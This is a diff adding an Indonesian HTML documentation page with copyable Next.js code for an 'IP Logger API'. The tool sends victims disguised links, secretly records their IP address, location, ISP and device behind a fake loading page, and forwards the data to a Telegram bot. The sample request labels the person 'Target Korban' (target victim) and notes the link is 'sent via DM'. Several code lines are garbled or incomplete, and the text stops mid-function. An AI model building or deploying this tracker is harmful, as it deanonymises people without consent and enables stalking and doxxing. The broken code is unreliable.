@@ -1,0 +1,1294 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>IP Logger API - Documentation</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+            color: #fff;
+            min-height: 100vh;
+            line-height: 1.6;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        header {
+            text-align: center;
+            padding: 60px 20px;
+            background: rgba(255,255,255,0.05);
+            border-radius: 20px;
+            margin-bottom: 40px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255,255,255,0.1);
+        }
+
+        h1 {
+            font-size: 3em;
+            margin-bottom: 10px;
+            background: linear-gradient(90deg, #00d2ff, #3a7bd5);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .subtitle {
+            font-size: 1.2em;
+            opacity: 0.8;
+            color: #a0aec0;
+        }
+
+        .badge {
+            display: inline-block;
+            padding: 8px 20px;
+            background: linear-gradient(90deg, #00d2ff, #3a7bd5);
+            border-radius: 20px;
+            font-weight: bold;
+            margin-top: 20px;
+            font-size: 0.9em;
+        }
+
+        .features {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+            gap: 25px;
+            margin-bottom: 50px;
+        }
+
+        .feature-card {
+            background: rgba(255,255,255,0.05);
+            padding: 30px;
+            border-radius: 15px;
+            border: 1px solid rgba(255,255,255,0.1);
+            transition: transform 0.3s, box-shadow 0.3s;
+        }
+
+        .feature-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 20px 40px rgba(0,0,0,0.3);
+        }
+
+        .feature-icon {
+            font-size: 2.5em;
+            margin-bottom: 15px;
+        }
+
+        .feature-card h3 {
+            color: #00d2ff;
+            margin-bottom: 10px;
+            font-size: 1.3em;
+        }
+
+        section {
+            background: rgba(255,255,255,0.03);
+            border-radius: 15px;
+            padding: 40px;
+            margin-bottom: 30px;
+            border: 1px solid rgba(255,255,255,0.08);
+        }
+
+        h2 {
+            color: #00d2ff;
+            margin-bottom: 25px;
+            font-size: 1.8em;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .code-block {
+            background: #1a1a2e;
+            border-radius: 12px;
+            padding: 25px;
+            margin: 20px 0;
+            overflow-x: auto;
+            border-left: 4px solid #00d2ff;
+            position: relative;
+        }
+
+        .code-block pre {
+            margin: 0;
+            font-family: 'Fira Code', 'Consolas', monospace;
+            font-size: 0.9em;
+            line-height: 1.8;
+            color: #e0e0e0;
+        }
+
+        .copy-btn {
+            position: absolute;
+            top: 15px;
+            right: 15px;
+            background: #00d2ff;
+            color: #000;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-weight: bold;
+            transition: all 0.3s;
+        }
+
+        .copy-btn:hover {
+            background: #00b8e6;
+            transform: scale(1.05);
+        }
+
+        .keyword { color: #ff79c6; }
+        .string { color: #f1fa8c; }
+        .function { color: #50fa7b; }
+        .comment { color: #6272a4; }
+        .number { color: #bd93f9; }
+        .property { color: #8be9fd; }
+
+        .endpoint-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 20px 0;
+        }
+
+        .endpoint-table th,
+        .endpoint-table td {
+            padding: 15px;
+            text-align: left;
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+        }
+
+        .endpoint-table th {
+            background: rgba(0,210,255,0.1);
+            color: #00d2ff;
+            font-weight: 600;
+        }
+
+        .endpoint-table tr:hover {
+            background: rgba(255,255,255,0.02);
+        }
+
+        .method-get {
+            background: #238636;
+            padding: 5px 12px;
+            border-radius: 5px;
+            font-weight: bold;
+            font-size: 0.85em;
+        }
+
+        .method-post {
+            background: #1f6feb;
+            padding: 5px 12px;
+            border-radius: 5px;
+            font-weight: bold;
+            font-size: 0.85em;
+        }
+
+        .folder-structure {
+            background: #0d1117;
+            border-radius: 12px;
+            padding: 25px;
+            font-family: 'Fira Code', monospace;
+            font-size: 0.9em;
+            line-height: 2;
+        }
+
+        .folder { color: #ffa657; }
+        .file { color: #79c0ff; }
+
+        .tabs {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+
+        .tab-btn {
+            padding: 12px 24px;
+            background: rgba(255,255,255,0.05);
+            border: 1px solid rgba(255,255,255,0.1);
+            color: #fff;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-weight: 500;
+        }
+
+        .tab-btn.active {
+            background: linear-gradient(90deg, #00d2ff, #3a7bd5);
+            border-color: transparent;
+        }
+
+        .tab-content {
+            display: none;
+        }
+
+        .tab-content.active {
+            display: block;
+        }
+
+        .env-example {
+            background: #1a1a2e;
+            padding: 20px;
+            border-radius: 10px;
+            font-family: monospace;
+            font-size: 0.95em;
+        }
+
+        .warning-box {
+            background: rgba(255,193,7,0.1);
+            border: 1px solid #ffc107;
+            border-radius: 10px;
+            padding: 20px;
+            margin: 20px 0;
+        }
+
+        .warning-box strong {
+            color: #ffc107;
+        }
+
+        .success-box {
+            background: rgba(40,167,69,0.1);
+            border: 1px solid #28a745;
+            border-radius: 10px;
+            padding: 20px;
+            margin: 20px 0;
+        }
+
+        .success-box strong {
+            color: #28a745;
+        }
+
+        footer {
+            text-align: center;
+            padding: 40px;
+            opacity: 0.6;
+            margin-top: 50px;
+        }
+
+        @media (max-width: 768px) {
+            h1 { font-size: 2em; }
+            section { padding: 25px; }
+            .code-block { padding: 15px; font-size: 0.8em; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Header -->
+        <header>
+            <h1>🌐 IP Logger API</h1>
+            <p class="subtitle">REST API untuk tracking & logging IP Address</p>
+            <span class="badge">⚡ Ready for Vercel Deployment</span>
+        </header>
+
+        <!-- Features -->
+        <div class="features">
+            <div class="feature-card">
+                <div class="feature-icon">🔗</div>
+                <h3>Generate Link Unik</h3>
+                <p>Buat link khusus untuk setiap target. Setiap link memiliki ID unik untuk tracking.</p>
+            </div>
+            <div class="feature-card">
+                <div class="feature-icon">📡</div>
+                <h3>Capture IP Real-time</h3>
+                <p>Tangkap IP address, User-Agent, Location, Device info saat user membuka link.</p>
+            </div>
+            <div class="feature-card">
+                <div class="feature-icon">🤖</div>
+                <h3>Bot Integration</h3>
+                <p>Kirim data IP langsung ke Telegram/Discord bot secara otomatis via webhook.</p>
+            </div>
+            <div class="feature-card">
+                <div class="feature-icon">⚡</div>
+                <h3>Vercel Ready</h3>
+                <p>Serverless deployment tanpa server management. Auto-scaling & global CDN.</p>
+            </div>
+        </div>
+
+        <!-- Tech Stack -->
+        <section id="tech-stack">
+            <h2>🛠️ Tech Stack</h2>
+            <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 20px;">
+                <div style="background: rgba(255,255,255,0.05); padding: 20px; border-radius: 10px; text-align: center;">
+                    <strong style="color: #000; background: #fff; padding: 5px 15px; border-radius: 5px;">Next.js 14</strong>
+                    <p style="margin-top: 10px; opacity: 0.8;">Framework utama</p>
+                </div>
+                <div style="background: rgba(255,255,255,0.05); padding: 20px; border-radius: 10px; text-align: center;">
+                    <strong style="color: #fff; background: #764abc; padding: 5px 15px; border-radius: 5px;">Vercel KV</strong>
+                    <p style="margin-top: 10px; opacity: 0.8;">Database (Redis)</p>
+                </div>
+                <div style="background: rgba(255,255,255,0.05); padding: 20px; border-radius: 10px; text-align: center;">
+                    <strong style="color: #fff; background: #0088cc; padding: 5px 15px; border-radius: 5px;">Telegram Bot</strong>
+                    <p style="margin-top: 10px; opacity: 0.8;">Notifikasi</p>
+                </div>
+                <div style="background: rgba(255,255,255,0.05); padding: 20px; border-radius: 10px; text-align: center;">
+                    <strong style="color: #fff; background: #f7df1e; padding: 5px 15px; border-radius: 5px; color: #000;">API Routes</strong>
+                    <p style="margin-top: 10px; opacity: 0.8;">Backend endpoints</p>
+                </div>
+            </div>
+        </section>
+
+        <!-- Folder Structure -->
+        <section id="structure">
+            <h2>📁 Project Structure</h2>
+            <div class="folder-structure">
+<span class="folder">ip-logger-api/</span><br>
+├── <span class="file">package.json</span><br>
+├── <span class="file">vercel.json</span><br>
+├── <span class="file">.env.local</span><br>
+├── <span class="file">next.config.js</span><br>
+├── <span class="folder">app/</span><br>
+│   ├── <span class="file">page.js</span>          <span class="comment"># Landing page tracker</span><br>
+│   ├── <span class="file">layout.js</span><br>
+│   └── <span class="folder">api/</span><br>
+│       ├── <span class="file">generate/route.js</span>   <span class="comment"># POST /api/generate</span><br>
+│       ├── <span class="file">track/[id]/route.js</span>  <span class="comment"># GET /api/track/:id</span><br>
+│       ├── <span class="file">logs/route.js</span>        <span class="comment"># GET /api/logs</span><br>
+│       └── <span class="file">webhook/route.js</span>     <span class="comment"># Internal webhook handler</span><br>
+└── <span class="folder">lib/</span><br>
+    ├── <span class="file">db.js</span>             <span class="comment"># Database helper</span><br>
+    ├── <span class="file">ip-info.js</span>        <span class="comment"># IP geolocation</span><br>
+    └── <span class="file">bot.js</span>            <span class="comment"># Bot notification</span>
+            </div>
+        </section>
+
+        <!-- API Endpoints -->
+        <section id="endpoints">
+            <h2>📡 API Endpoints</h2>
+            
+            <table class="endpoint-table">
+                <thead>
+                    <tr>
+                        <th>Method</th>
+                        <th>Endpoint</th>
+                        <th>Description</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr>
+                        <td><span class="method-post">POST</span></td>
+                        <td>/api/generate</td>
+                        <td>Generate tracking link baru</td>
+                    </tr>
+                    <tr>
+                        <td><span class="method-get">GET</span></td>
+                        <td>/api/track/:id</td>
+                        <td>Capture IP & redirect</td>
+                    </tr>
+                    <tr>
+                        <td><span class="method-get">GET</span></td>
+                        <td>/api/logs</td>
+                        <td>Ambil semua logs (admin)</td>
+                    </tr>
+                    <tr>
+                        <td><span class="method-get">GET</span></td>
+                        <td>/track/:id</td>
+                        <td>Landing page untuk target</td>
+                    </tr>
+                </tbody>
+            </table>
+        </section>
+
+        <!-- Code Implementation -->
+        <section id="implementation">
+            <h2>💻 Implementation Code</h2>
+            
+            <div class="tabs">
+                <button class="tab-btn active" onclick="showTab('generate')">1. Generate API</button>
+                <button class="tab-btn" onclick="showTab('track')">2. Track API</button>
+                <button class="tab-btn" onclick="showTab('landing')">3. Landing Page</button>
+                <button class="tab-btn" onclick="showTab('bot')">4. Bot Integration</button>
+                <button class="tab-btn" onclick="showTab('db')">5. Database</button>
+                <button class="tab-btn" onclick="showTab('config')">6. Config Files</button>
+            </div>
+
+            <!-- Tab 1: Generate API -->
+            <div id="tab-generate" class="tab-content active">
+                <h3 style="color: #00d2ff; margin-bottom: 15px;">📝 app/api/generate/route.js</h3>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="keyword">import</span> { <span class="property">nanoid</span> } <span class="keyword">from</span> <span class="string">'nanoid'</span>;
+<span class="keyword">import</span> { <span class="property">db</span> } <span class="keyword">from</span> <span class="string">'@/lib/db'</span>;
+
+<span class="keyword">export async function</span> <span class="function">POST</span>(<span class="property">request</span>) {
+  <span class="keyword">try</span> {
+    <span class="keyword">const</span> { <span class="property">redirect_url</span>, <span class="property">custom_name</span>, <span class="property">note</span> } = <span class="keyword">await</span> request.<span class="function">json</span>();
+    
+    <span class="comment">// Generate unique ID (7 chars)</span>
+    <span class="keyword">const</span> <span class="property">trackingId</span> = <span class="function">nanoid</span>(<span class="number">7</span>);
+    
+    <span class="comment">// Create tracking record</span>
+    <span class="keyword">const</span> <span class="property">trackingData</span> = {
+      <span class="property">id</span>: trackingId,
+      <span class="property">redirect_url</span>: redirect_url || <span class="string">'https://google.com'</span>,
+      <span class="property">custom_name</span>: custom_name || <span class="string">'Unnamed Target'</span>,
+      <span class="property">note</span>: note || <span class="string">''</span>,
+      <span class="property">created_at</span>: <span class="keyword">new</span> <span class="function">Date</span>().<span class="function">toISOString</span>(),
+      <span class="property">clicks</span>: <span class="number">0</span>,
+      <span class="property">status</span>: <span class="string">'active'</span>
+    };
+    
+    <span class="comment">// Save to database</span>
+    <span class="keyword">await</span> db.<span class="function">set</span>(<span class="string">`tracking:`span>${trackingId}`, <span class="property">trackingData</span>);
+    
+    <span class="comment">// Return generated link</span>
+    <span class="keyword">const</span> <span class="property">baseUrl</span> = process.env.<span class="property">NEXT_PUBLIC_APP_URL</span> || <span class="string">'http://localhost:3000'</span>;
+    
+    <span class="keyword">return</span> Response.<span class="function">json</span>({
+      <span class="property">success</span>: <span class="keyword">true</span>,
+      <span class="property">data</span>: {
+        <span class="property">tracking_id</span>: trackingId,
+        <span class="property">tracking_link</span>: <span class="string">`${baseUrl}/track/${trackingId}`</span>,
+        <span class="property">api_endpoint</span>: <span class="string">`${baseUrl}/api/track/${trackingId}`</span>,
+        ...<span class="property">trackingData</span>
+      }
+    });
+    
+  } <span class="keyword">catch</span> (<span class="property">error</span>) {
+    <span class="keyword">return</span> Response.<span class="function">json</span>({
+      <span class="property">success</span>: <span class="keyword">false</span>,
+      <span class="property">error</span>: error.<span class="property">message</span>
+    }, { <span class="property">status</span>: <span class="number">500</span> });
+  }
+}</pre>
+                </div>
+
+                <div class="success-box">
+                    <strong>✅ Example Request:</strong>
+                    <pre style="margin-top: 10px; font-family: monospace;">
+POST /api/generate
+{
+  "redirect_url": "https://youtube.com/watch?v=dQw4w9WgXcQ",
+  "custom_name": "Target Korban",
+  "note": "Dikirim via DM"
+}</pre>
+                </div>
+            </div>
+
+            <!-- Tab 2: Track API -->
+            <div id="tab-track" class="tab-content">
+                <h3 style="color: #00d2ff; margin-bottom: 15px;">🎯 app/api/track/[id]/route.js</h3>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="keyword">import</span> { <span class="property">db</span> } <span class="keyword">from</span> <span class="string">'@/lib/db'</span>;
+<span class="keyword">import</span> { <span class="function">getIPInfo</span>, <span class="function">getClientIP</span> } <span class="keyword">from</span> <span class="string">'@/lib/ip-info'</span>;
+<span class="keyword">import</span> { <span class="function">sendToBot</span> } <span class="keyword">from</span> <span class="string">'@/lib/bot'</span>;
+
+<span class="keyword">export async function</span> <span class="function">GET</span>(<span class="property">request</span>, { <span class="property">params</span> }) {
+  <span class="keyword">const</span> { <span class="property">id</span> } = params;
+  
+  <span class="keyword">try</span> {
+    <span class="comment">// Check if tracking exists</span>
+    <span class="keyword">const</span> <span class="property">tracking</span> = <span class="keyword">await</span> db.<span class="function">get</span>(<span class="string">`tracking:`span>${id}`);
+    
+    <span class="keyword">if</span> (!<span class="property">tracking</span>) {
+      <span class="keyword">return</span> Response.<span class="function">json</span>({ 
+        <span class="property">error</span>: <span class="string">'Tracking not found'</span> 
+      }, { <span class="property">status</span>: <span class="number">404</span> });
+    }
+    
+    <span class="comment">// Get client IP and info</span>
+    <span class="keyword">const</span> <span class="property">clientIP</span> = <span class="function">getClientIP</span>(request);
+    <span class="keyword">const</span> <span class="property">ipInfo</span> = <span class="keyword">await</span> <span class="function">getIPInfo</span>(<span class="property">clientIP</span>);
+    
+    <span class="comment">// Get User-Agent details</span>
+    <span class="keyword">const</span> <span class="property">userAgent</span> = request.headers.<span class="function">get</span>(<span class="string">'user-agent'</span>) || <span class="string">''</span>;
+    
+    <span class="comment">// Create log entry</span>
+    <span class="keyword">const</span> <span class="property">logEntry</span> = {
+      <span class="property">log_id</span>: <span class="function">nanoid</span>(<span class="number">10</span>),
+      <span class="property">tracking_id</span>: id,
+      <span class="property">ip</span>: <span class="property">clientIP</span>,
+      <span class="property">timestamp</span>: <span class="keyword">new</span> <span class="function">Date</span>().<span class="function">toISOString</span>(),
+      <span class="property">user_agent</span>: <span class="property">userAgent</span>,
+      <span class="property">...ipInfo</span>,
+      <span class="property">referer</span>: request.headers.<span class="function">get</span>(<span class="string">'referer'</span>) || <span class="string">'direct'</span>,
+      <span class="property">language</span>: request.headers.<span class="function">get</span>(<span class="string">'accept-language'</span>) || <span class="string">''</span>
+    };
+    
+    <span class="comment">// Save log to database</span>
+    <span class="keyword">await</span> db.<span class="function">push</span>(<span class="string">`logs:`span>${id}`, <span class="property">logEntry</span>);
+    
+    <span class="comment">// Update click count</span>
+    <span class="keyword">await</span> db.<span class="function">update</span>(<span class="string">`tracking:`span>${id}`, {
+      <span class="property">clicks</span>: <span class="property">tracking</span>.clicks + <span class="number">1</span>,
+      <span class="property">last_click</span>: <span class="property">logEntry</span>.timestamp
+    });
+    
+    <span class="comment">// Send notification to bot</span>
+    <span class="keyword">await</span> <span class="function">sendToBot</span>(<span class="property">logEntry</span>, <span class="property">tracking</span>);
+    
+    <span class="comment">// Return redirect URL for client-side handling</span>
+    <span class="keyword">return</span> Response.<span class="function">json</span>({
+      <span class="property">success</span>: <span class="keyword">true</span>,
+      <span class="property">redirect_to</span>: <span class="property">tracking</span>.redirect_url,
+      <span class="property">captured_data</span>: <span class="property">logEntry</span>
+    });
+    
+  } <span class="keyword">catch</span> (<span class="property">error</span>) {
+    <span class="keyword">return</span> Response.<span class="function">json</span>({
+      <span class="property">success</span>: <span class="keyword">false</span>,
+      <span class="property">error</span>: error.<span class="property">message</span>
+    }, { <span class="property">status</span>: <span class="number">500</span> });
+  }
+}</pre>
+                </div>
+            </div>
+
+            <!-- Tab 3: Landing Page -->
+            <div id="tab-landing" class="tab-content">
+                <h3 style="color: #00d2ff; margin-bottom: 15px;">🎨 app/track/[id]/page.js (Landing Page Target)</h3>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="keyword">import</span> <span class="string">'./styles.css'</span>;
+
+<span class="keyword">export default function</span> <span class="function">TrackPage</span>({ <span class="property">params</span> }) {
+  <span class="keyword">return</span> (
+    &lt;<span class="function">html</span>&gt;
+      &lt;<span class="function">body</span>&gt;
+        &lt;<span class="function">div</span> className=<span class="string">"loader-container"</span>&gt;
+          &lt;<span class="function">div</span> className=<span class="string">"spinner"</span>&gt;&lt;/<span class="function">div</span>&gt;
+          &lt;<span class="function">p</span>&gt;Loading...&lt;/<span class="function">p</span>&gt;
+        &lt;/<span class="function">div</span>&gt;
+
+        &lt;<span class="function">script</span>
+          <span class="property">dangerouslySetInnerHTML</span>={{ 
+            __html: `
+              (async () => {
+                const id = '${params.id}';
+                
+                // Call track API
+                const response = await fetch('/api/track/' + id);
+                const data = await response.json();
+                
+                if (data.success) {
+                  // Redirect after capturing
+                  setTimeout(() => {
+                    window.location.href = data.redirect_to;
+                  }, 1500); // 1.5s delay untuk realistis
+                } else {
+                  window.location.href = 'https://google.com';
+                }
+              })();
+            ` 
+          }}
+        /&gt;
+      &lt;/<span class="function">body</span>&gt;
+    &lt;/<span class="function">html</span>&gt;
+  );
+}</pre>
+                </div>
+
+                <h4 style="color: #00d2ff; margin: 25px 0 15px;">📄 app/track/[id]/styles.css</h4>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre>.<span class="property">loader-container</span> {
+  <span class="property">display</span>: flex;
+  <span class="property">justify-content</span>: center;
+  <span class="property">align-items</span>: center;
+  <span class="property">height</span>: <span class="number">100vh</span>;
+  <span class="property">flex-direction</span>: column;
+  <span class="property">background</span>: <span class="string">#ffffff</span>;
+  <span class="property">font-family</span>: -apple-system, BlinkMacSystemFont, <span class="string">'Segoe UI'</span>, Roboto;
+}
+
+.<span class="property">spinner</span> {
+  <span class="property">width</span>: <span class="number">50px</span>;
+  <span class="property">height</span>: <span class="number">50px</span>;
+  <span class="property">border</span>: <span class="number">4px</span> solid <span class="string">#f3f3f3</span>;
+  <span class="property">border-top</span>: <span class="number">4px</span> solid <span class="string">#3498db</span>;
+  <span class="property">border-radius</span>: <span class="number">50%</span>;
+  <span class="property">animation</span>: spin <span class="number">1s</span> linear infinite;
+}
+
+@<span class="keyword">keyframes</span> spin {
+  <span class="number">0%</span> { <span class="property">transform</span>: <span class="function">rotate</span>(<span class="number">0deg</span>); }
+  <span class="number">100%</span> { <span class="property">transform</span>: <span class="function">rotate</span>(<span class="number">360deg</span>); }
+}</pre>
+                </div>
+            </div>
+
+            <!-- Tab 4: Bot Integration -->
+            <div id="tab-bot" class="tab-content">
+                <h3 style="color: #00d2ff; margin-bottom: 15px;">🤖 lib/bot.js (Telegram Bot)</h3>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="keyword">const</span> <span class="property">TELEGRAM_BOT_TOKEN</span> = process.env.<span class="property">TELEGRAM_BOT_TOKEN</span>;
+<span class="keyword">const</span> <span class="property">TELEGRAM_CHAT_ID</span> = process.env.<span class="property">TELEGRAM_CHAT_ID</span>;
+
+<span class="keyword">export async function</span> <span class="function">sendToBot</span>(<span class="property">logData</span>, <span class="property">trackingInfo</span>) {
+  <span class="keyword">if</span> (!<span class="property">TELEGRAM_BOT_TOKEN</span> || !<span class="property">TELEGRAM_CHAT_ID</span>) {
+    console.<span class="function">log</span>(<span class="string">'⚠️ Bot credentials not configured'</span>);
+    <span class="keyword">return</span>;
+  }
+
+  <span class="comment">// Format message</span>
+  <span class="keyword">const</span> <span class="property">message</span> = `
+🎯 <b>NEW IP CAPTURED!</b>
+
+📍 <b>Target:</b> ${trackingInfo.custom_name}
+🆔 <b>Tracking ID:</b> <code>${logData.tracking_id}</code>
+
+🌐 <b>IP Address:</b> <code>${logData.ip}</code>
+🗺️ <b>Location:</b> ${logData.city}, ${logData.country} (${logData.region})
+🌍 <b>ISP:</b> ${logData.isp}
+📱 <b>Device:</b> ${parseUA(logData.user_agent)}
+⏰ <b>Time:</b> ${new Date(logData.timestamp).toLocaleString('id-ID')}
+
+📝 <b>Note:</b> ${trackingInfo.note || '-'}
+🔗 <b>Referer:</b> ${logData.referer}
+
+— IP Logger Bot —
+  `.trim();
+
+  <span class="keyword">try</span> {
+    <span class="keyword">const</span> <span class="property">response</span> = <span class="keyword">await</span> <span class="function">fetch</span>(
+      <span class="string">`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`</span>,
+      {
+        method: <span class="string">'POST'</span>,
+        headers: { <span class="string">'Content-Type'</span>: <span class="string">'application/json'</span> },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          parse_mode: <span class="string">'HTML'</span>,
+          disable_web_page_preview: true
+        })
+      }
+    );
+
+    <span class="keyword">const</span> <span class="property">result</span> = <span class="keyword">await</span> response.<span class="function">json</span>();
+    
+    <span class="keyword">if</span> (!result.ok) {
+      console.error(<span class="string">'Telegram error:'</span>, result);
+    }
+    
+    <span class="keyword">return</span> result;
+  } <span class="keyword">catch</span> (<span class="property">error</span>) {
+    console.error(<span class="string">'Failed to send to Telegram:'</span>, error);
+  }
+}
+
+<span class="comment">// Parse User-Agent string</span>
+<span class="keyword">function</span> <span class="function">parseUA</span>(<span class="property">ua</span>) {
+  <span class="keyword">if</span> (!<span class="property">ua</span>) <span class="keyword">return</span> <span class="string">'Unknown'</span>;
+  
+  <span class="keyword">let</span> <span class="property">device</span> = <span class="string">'Desktop'</span>;
+  <span class="keyword">let</span> <span class="property">browser</span> = <span class="string">'Unknown'</span>;
+  <span class="keyword">let</span> <span class="property">os</span> = <span class="string">'Unknown'</span>;
+
+  <span class="comment">// Detect device type</span>
+  <span class="keyword">if</span> (/Mobile|Android|iPhone/i.test(ua)) device = <span class="string">'📱 Mobile'</span>;
+  <span class="keyword">else if</span> (/Tablet|iPad/i.test(ua)) device = <span class="string">'📱 Tablet'</span>;
+  <span class="keyword">else</span> device = <span class="string">'💻 Desktop'</span>;
+
+  <span class="comment">// Detect browser</span>
+  <span class="keyword">if</span> (/Chrome/i.test(ua)) browser = <span class="string">'Chrome'</span>;
+  <span class="keyword">else if</span> (/Firefox/i.test(ua)) browser = <span class="string">'Firefox'</span>;
+  <span class="keyword">else if</span> (/Safari/i.test(ua)) browser = <span class="string">'Safari'</span>;
+  <span class="keyword">else if</span> (/Edge/i.test(ua)) browser = <span class="string">'Edge'</span>;
+
+  <span class="comment">// Detect OS</span>
+  <span class="keyword">if</span> (/Windows/i.test(ua)) os = <span class="string">'Windows'</span>;
+  <span class="keyword">else if</span> (/Mac/i.test(ua)) os = <span class="string">'macOS'</span>;
+  <span class="keyword">else if</span> (/Linux/i.test(ua)) os = <span class="string">'Linux'</span>;
+  <span class="keyword">else if</span> (/Android/i.test(ua)) os = <span class="string">'Android'</span>;
+  <span class="keyword">else if</span> (/iOS|iPhone|iPad/i.test(ua)) os = <span class="string">'iOS'</span>;
+
+  <span class="keyword">return</span> <span class="string">`${device} | ${browser} on ${os}`</span>;
+}</pre>
+                </div>
+
+                <div class="warning-box">
+                    <strong>⚠️ Cara Setup Telegram Bot:</strong>
+                    <ol style="margin-top: 10px; padding-left: 20px;">
+                        <li>Buka <strong>@BotFather</strong> di Telegram</li>
+                        <li>Kirim <code>/newbot</code> dan ikuti instruksi</li>
+                        <li>Copy <strong>Bot Token</strong></li>
+                        <li>Dapatkan <strong>Chat ID</strong> dari @userinfobot</li>
+                        <li>Masukkan ke environment variables</li>
+                    </ol>
+                </div>
+            </div>
+
+            <!-- Tab 5: Database -->
+            <div id="tab-db" class="tab-content">
+                <h3 style="color: #00d2ff; margin-bottom: 15px;">🗄️ lib/db.js (Vercel KV Helper)</h3>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="keyword">import</span> { <span class="property">kv</span> } <span class="keyword">from</span> <span class="string">'@vercel/kv'</span>;
+
+<span class="keyword">export const</span> <span class="property">db</span> = {
+  <span class="comment">// Get value by key</span>
+  <span class="keyword">async</span> <span class="function">get</span>(<span class="property">key</span>) {
+    <span class="keyword">return await</span> kv.<span class="function">get</span>(key);
+  },
+
+  <span class="comment">// Set value with optional TTL (seconds)</span>
+  <span class="keyword">async</span> <span class="function">set</span>(<span class="property">key</span>, <span class="property">value</span>, <span class="property">ttl</span> = null) {
+    <span class="keyword">if</span> (<span class="property">ttl</span>) {
+      <span class="keyword">return await</span> kv.<span class="function">setex</span>(key, ttl, JSON.<span class="function">stringify</span>(value));
+    }
+    <span class="keyword">return await</span> kv.<span class="function">set</span>(key, JSON.<span class="function">stringify</span>(value));
+  },
+
+  <span class="comment">// Push to list</span>
+  <span class="keyword">async</span> <span class="function">push</span>(<span class="property">key</span>, <span class="property">value</span>) {
+    <span class="keyword">return await</span> kv.<span class="function">rpush</span>(key, JSON.<span class="function">stringify</span>(value));
+  },
+
+  <span class="comment">// Get all items from list</span>
+  <span class="keyword">async</span> <span class="function">getList</span>(<span class="property">key</span>) {
+    <span class="keyword">const</span> <span class="property">items</span> = <span class="keyword">await</span> kv.<span class="function">lrange</span>(key, <span class="number">0</span>, -<span class="number">1</span>);
+    <span class="keyword">return</span> items ? items.<span class="function">map</span>(item => JSON.<span class="function">parse</span>(item)) : [];
+  },
+
+  <span class="comment">// Update specific fields in hash/object</span>
+  <span class="keyword">async</span> <span class="function">update</span>(<span class="property">key</span>, <span class="property">updates</span>) {
+    <span class="keyword">const</span> <span class="property">current</span> = <span class="keyword">await</span> <span class="keyword">this</span>.<span class="function">get</span>(key);
+    <span class="keyword">const</span> <span class="property">updated</span> = { ...current, ...updates };
+    <span class="keyword">return await</span> <span class="keyword">this</span>.<span class="function">set</span>(key, updated);
+  },
+
+  <span class="comment">// Delete key</span>
+  <span class="keyword">async</span> <span class="function">delete</span>(<span class="property">key</span>) {
+    <span class="keyword">return await</span> kv.<span class="function">del</span>(key);
+  },
+
+  <span class="comment">// Check if key exists</span>
+  <span class="keyword">async</span> <span class="function">exists</span>(<span class="property">key</span>) {
+    <span class="keyword">return await</span> kv.<span class="function">exists</span>(key) === <span class="number">1</span>;
+  }
+};</pre>
+                </div>
+
+                <h4 style="color: #00d2ff; margin: 25px 0 15px;">🌍 lib/ip-info.js (IP Geolocation)</h4>
+                <div class="code-block">
+                    <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+<pre><span class="keyword">export function</span> <span class="function">getClientIP</span>(request) {
+  <span class="comment">// Check headers in order of reliability</span>
+  <span class="keyword">return</span> (
+    request.headers.<span class="function">get</span>(<span class="string">'x-forwarded-for'</span>)?.<span class="function">split</span>(<span class="string">','</span>)[<span class="number">0</span>]?.trim() ||
+    request.headers.<span class="function">get</span>(<span class="string">'x-real-ip'</span>) ||
+    request.headers.<span class="function">get</span>(<span class="string">'cf-connecting-ip'</span>) ||
+    <span class="string">'unknown'
+};
+
+<span class="keyword">export async function</span> <span class="function">getIPInfo</span>(<span class="property">ip</span>) {
+  <span class="keyword">try</span> {
+    <span class="comment">// Free IP geolocation API (ip-api.com)</span>
+    <span class="keyword">const</span> <span class="property">response</span> = <span class="keyword">await</span> <span class="function">fetch</span>(
+      <span class="string">`http://ip-api.com/json/${ip}?fields=status,country,countryCode,region,city,zip,lat,lon,timezone,isp,org,as,query`</span>
+    );
+    
+    <span class="keyword">const</span> <span class="property">data</span> = <span class="keyword">await</span> response.<span class="function">json</span>();
+    
+    <span class="keyword">if</span> (data.status === <span class="string">'success'</span>) {
+      <span class="keyword">return</span> {
+        <span class="property">country</span>: data.country,
+        <span class="property">country_code</span>: data.countryCode,
+        <span class="property">region</span>: data.regionName,
+        <span class="property">city</span>: data.city,
+        <span class="property">zip</span>: data.zip,
+        <span class="property">latitude</span>: data.lat,
+        <span class="property">longitude</span>: data.lon,
+        <span class="property">timezone</span>: data.timezone,
+        <span class="property">isp</span>: data.isp,
+        <span class="property">org</span>: data.org,
